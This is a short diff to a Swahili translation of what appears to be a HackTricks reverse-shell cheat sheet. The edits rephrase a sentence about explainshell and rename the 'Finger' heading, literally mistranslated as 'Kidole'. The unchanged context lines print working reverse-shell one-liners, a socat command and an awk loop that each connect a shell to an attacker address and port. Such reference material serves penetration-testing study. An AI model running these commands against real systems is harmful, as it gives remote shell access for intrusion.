@@ -2,7 +2,7 @@
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**Ikiwa una maswali kuhusu shelli hizi, unaweza kuziangalia kwa kutumia** [**https://explainshell.com/**](https://explainshell.com/).<sup>[[9]](#references)</sup>
+Ikiwa una maswali kuhusu ganda lolote kati ya haya, unaweza kuyakagua kwa [explainshell](https://explainshell.com/).<sup>[[9]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="full-tty"></span>TTY Kamili
 
@@ -411,7 +411,7 @@ victim> socat TCP4:<attackers_ip>:1337 EXEC:bash,pty,stderr,setsid,sigint,sane
 awk 'BEGIN {s = "/inet/tcp/0/<IP>/<PORT>"; while(42) { do{ printf "shell>" |& s; s |& getline c; if(c){ while ((c |& getline) > 0) print $0 |& s; close(c); } } while(c != "exit") close(s); }}' /dev/null
 ```
 
-## Finger
+## <span class="translation-source-anchor" id="finger"></span>Kidole
 
 **Mshambuliaji**
 
